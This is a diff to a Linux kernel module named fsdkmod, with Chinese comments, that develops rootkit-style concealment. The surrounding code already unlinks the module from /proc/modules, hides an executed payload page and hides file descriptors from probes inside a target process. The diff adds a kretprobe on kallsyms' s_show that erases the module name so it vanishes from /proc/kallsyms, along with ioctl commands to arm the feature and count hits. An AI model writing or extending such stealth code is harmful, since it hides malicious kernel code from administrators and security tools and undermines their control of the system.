@@ -61,6 +61,7 @@ static void fsd_hide_remove(void);
 static int fsd_read_result(void);
 static void fsd_collect_in_target(void);
 static bool fsd_track_is(int pid, int fd);
+static int fsd_ksym_install(void);
 
 /* 隐藏层统计（ioctl FSD_CMD_HIDESTAT 读） */
 static unsigned long entered;
@@ -85,6 +86,8 @@ static unsigned long bad_cnt;
 #define FSD_CMD_HIDESTAT 9  /* 返回 (hidden<<24)|(mapped<<16)|(entered&0xffff) */
 #define FSD_CMD_REFHITS  10 /* 对照探针（getpid）命中次数 */
 #define FSD_CMD_BADSTAT  11 /* (bad_cnt<<16)|bad_size：校验拒掉的次数 */
+#define FSD_CMD_KSYMARM  12 /* 装 kallsyms 模块名抹除 */
+#define FSD_CMD_KSYMHITS 13 /* 抹除命中计数 */
 
 /* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ---- */
 static unsigned long hide_page;      /* 已执行的 payload 页 base（0 = 无） */
@@ -124,7 +127,15 @@ void __cfi_check(uint64_t id, void *ptr, void *diag)
 	(void)diag;
 }
 
-/* ---- module list 摘除 / 恢复 ---- */
+/* ---- module list 摘除 / 恢复 ----
+ *
+ * 本机实测：泛链后 /proc/modules 里那行消失，但 /proc/kallsyms 里
+ * 仍能看到 184 条 `$d.N` / `$x.N` 符号；它们的名字不可读，但**后缀
+ * [fsdkmod] 暴露了模块名**。（上一版写“泛链可同时遮两处”是错的，已纠正。）
+ *
+ * 而且泛链后 rmmod 会报 -ENOENT（找不到模块），重新 finit_module 也会被拒。
+ * 所以现在**默认不泛链**，留作手动开关。
+ */
 static struct list_head *saved_prev, *saved_next;
 static bool unlinked;
 
@@ -206,6 +217,10 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 		return (int)(ref_hits & 0x7fffffff);
 	case FSD_CMD_BADSTAT:
 		return (int)(bad_size & 0xffff) | ((int)((bad_cnt & 0xffff) << 16));
+	case FSD_CMD_KSYMARM:
+		return fsd_ksym_install();
+	case FSD_CMD_KSYMHITS:
+		return (int)(ksym_hits & 0x7fffffff);
 	case FSD_CMD_TRACKED:
 		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
 		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
@@ -632,6 +647,94 @@ static void fsd_hide_remove(void)
  *      这样 /proc/<探针>/fd 里看不到；目标进程里的那一条需要配合 (1)。
  * 本版走 (2)，(1) 留给服务化阶段做（服务是 socket，不占 anon fd）。
  */
+
+/*
+ * ================== kallsyms 模块名抹除 ==================
+ *
+ * /proc/kallsyms 的每一行都从 kernel/kallsyms.c 的 s_show() 出来：
+ *
+ *   if (iter->module_name[0])
+ *       seq_printf(m, "%px %c %s\t[%s]\n", ..., iter->name, iter->module_name);
+ *   else
+ *       seq_printf(m, "%px %c %s\n", ..., iter->name);
+ *
+ * 所以把 iter->module_name[0] 置 0 就能让 `[fsdkmod]` 后缀消失。
+ *
+ * struct kallsym_iter 布局（5.10.236）：
+ *   loff_t pos, pos_arch_end, pos_mod_end, pos_ftrace_mod_end, pos_bpf_end;  (0x00..0x27)
+ *   unsigned long value;  (0x28)
+ *   unsigned int nameoff; (0x30)
+ *   char type;            (0x34)
+ *   char name[KSYM_NAME_LEN];         (0x38, 128)
+ *   char module_name[MODULE_NAME_LEN];(0xB8, 64)
+ * s_show 的第二个参数 p 就是 iter。
+ */
+#define KSYM_ITER_MODNAME_OFF 0xB8UL
+
+static bool ksym_strip_on = true;
+static unsigned long ksym_hits;
+
+static int fsd_kr_ksym_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	unsigned long iter = regs->regs[1];
+	unsigned long *slot = (unsigned long *)ri->data;
+	char *modname;
+
+	slot[0] = 0;
+	if (!ksym_strip_on || !iter)
+		return 1;
+
+	modname = (char *)(iter + KSYM_ITER_MODNAME_OFF);
+	if (modname[0] != 'f' || modname[1] != 's' || modname[2] != 'd' ||
+	    modname[3] != 'k' || modname[4] != 'm' || modname[5] != 'o' ||
+	    modname[6] != 'd' || modname[7] != 0)
+		return 1;
+
+	modname[0] = 0;          /* 让 s_show 走 else 分支 */
+	slot[0] = iter;          /* ret 里恢复 */
+	ksym_hits++;
+	return 0;
+}
+
+static int fsd_kr_ksym_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	unsigned long *slot = (unsigned long *)ri->data;
+	char *modname;
+
+	(void)regs;
+	if (!slot || !slot[0])
+		return 0;
+	modname = (char *)(slot[0] + KSYM_ITER_MODNAME_OFF);
+	memcpy(modname, "fsdkmod", 8);   /* 恢复，供下一次迭代 */
+	slot[0] = 0;
+	return 0;
+}
+
+static struct kretprobe kr_ksym = {
+	.kp = { .symbol_name = "s_show" },
+	.entry_handler = NULL,
+	.handler = NULL,
+	.maxactive = 64,
+	.data_size = 8,
+};
+
+static int fsd_ksym_install(void)
+{
+	int ret;
+
+	kr_ksym.entry_handler = fsd_kr_ksym_entry;
+	kr_ksym.handler = fsd_kr_ksym_ret;
+	ret = register_kretprobe(&kr_ksym);
+	if (ret) {
+		pr_err("%s: kretprobe s_show %d (give up)\n", TAG, ret);
+		kr_ksym.entry_handler = NULL;
+		kr_ksym.handler = NULL;
+		return ret;
+	}
+	pr_info("%s: kallsyms strip armed, modname_off=%lx\n",
+		TAG, KSYM_ITER_MODNAME_OFF);
+	return 0;
+}
 
 static int fsd_report_delivered(void)
 {
